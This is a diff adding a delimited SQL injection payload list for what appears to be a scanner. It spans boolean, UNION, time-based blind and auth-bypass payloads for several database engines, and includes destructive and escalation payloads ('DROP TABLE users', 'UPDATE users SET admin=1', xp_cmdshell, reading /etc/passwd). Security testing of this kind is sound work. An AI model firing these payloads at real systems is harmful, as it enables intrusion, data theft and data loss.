@@ -1,0 +1,97 @@
+# SQLi Payloads - Advanced Testing
+# Format: payload|search_term|type|severity|timeBased
+
+# Basic Error Detection
+'|error|error|medium|false
+''|error|error|low|false
+`|error|error|low|false
+"|error|error|medium|false
+
+# Boolean-Based SQLi
+' OR '1'='1|1=1|boolean|high|false
+' OR 1=1--|1=1|boolean|high|false
+' OR 1=1#|1=1|boolean|high|false
+' OR '1'='1'--|1=1|boolean|medium|false
+" OR "1"="1|1=1|boolean|medium|false
+' OR ''='|1=1|boolean|high|false
+' OR 1 IN (1)|1=1|boolean|high|false
+' AND 1=1--|1=1|boolean|medium|false
+' AND 1=2--|1=1|boolean|high|false
+
+# Auth Bypass
+admin'--|admin|auth_bypass|high|false
+admin'#|admin|auth_bypass|high|false
+' OR 'a'='a|a=a|auth_bypass|high|false
+admin' OR 1=1--|admin|auth_bypass|critical|false
+
+# Comment-Based
+'/**/OR/**/1=1--|1=1|boolean|high|false
+'/*!50000OR*/1=1--|1=1|boolean|high|false
+
+# UNION-Based
+' UNION SELECT 1--|union|union|critical|false
+' UNION SELECT 1,2--|union|union|critical|false
+' UNION SELECT 1,2,3--|union|union|critical|false
+' UNION SELECT NULL--|union|union|critical|false
+' UNION SELECT 1,1,1,1--|union|union|critical|false
+' UNION ALL SELECT 1--|union|union|critical|false
+
+# Database Extraction
+' UNION SELECT @@version--|version|union|critical|false
+' UNION SELECT user()--|user|union|critical|false
+' UNION SELECT table_name FROM information_schema.tables--|table|union|critical|false
+' UNION SELECT column_name FROM information_schema.columns--|column|union|critical|false
+
+# Time-Based Blind SQLi
+' OR SLEEP(5)--|sleep|time|critical|true
+1' AND SLEEP(5)--|sleep|time|critical|true
+' AND (SELECT SLEEP(5))--|sleep|time|critical|true
+' OR BENCHMARK(50000000,MD5('test'))--|benchmark|time|critical|true
+'; WAITFOR DELAY '0:0:5'--|waitfor|time|critical|true
+1 WAITFOR DELAY '0:0:5'--|waitfor|time|critical|true
+
+# Oracle Time-Based
+' OR DBMS_LOCK.SLEEP(5)--|oracle_sleep|time|critical|true
+' AND DBMS_LOCK.SLEEP(5)--|oracle_sleep|time|critical|true
+' OR DBMS_PIPE.RECEIVE_MESSAGE('x',5)--|oracle_pipe|time|critical|true
+
+# Conditional Time-Based
+' AND IF(1=1,SLEEP(5),0)--|if_sleep|time|critical|true
+' AND IF(1=2,SLEEP(5),0)--|if_sleep|time|critical|true
+
+# Boolean-Based Blind
+' AND 1=1--|blind|boolean|high|false
+' AND 1=2--|blind|boolean|high|false
+1' AND '1'='1--|blind|boolean|high|false
+1' AND '1'='2--|blind|boolean|high|false
+
+# Stacked Queries
+'; DROP TABLE users--|stacked|critical|critical|false
+'; SELECT * FROM users--|stacked|high|critical|false
+'; UPDATE users SET admin=1--|stacked|critical|critical|false
+
+# RCE via SQLi
+'; EXEC xp_cmdshell 'dir'--|rce|rce|critical|false
+'; SELECT LOAD_FILE('/etc/passwd')--|rce|rce|critical|false
+
+# Advanced Error-Based
+' AND extractvalue(1,concat(0x7e,@@version))--|xpath|error|critical|false
+' AND updatexml(1,concat(0x7e,@@version),1)--|xpath|error|critical|false
+
+# PostgreSQL
+'; SELECT version();--|postgres|union|critical|false
+' OR 1=1;--|postgres|boolean|critical|false
+' AND pg_sleep(5)--|postgres|time|critical|true
+' OR (SELECT pg_sleep(5))--|postgres|time|critical|true
+' AND (SELECT pg_sleep(5) FROM pg_sleep(5))--|postgres|time|critical|true
+
+# MSSQL
+' UNION SELECT @@version--|mssql|union|critical|false
+'; WAITFOR DELAY '00:00:05'--|mssql|time|critical|true
+
+# SQLite
+' UNION SELECT sqlite_version()--|sqlite|union|critical|false
+' AND (SELECT SLEEP(5))--|sqlite|time|critical|true
+
+# NoSQL (attempted via SQL injector)
+' || 1==1 || '|union|nosql|medium|false
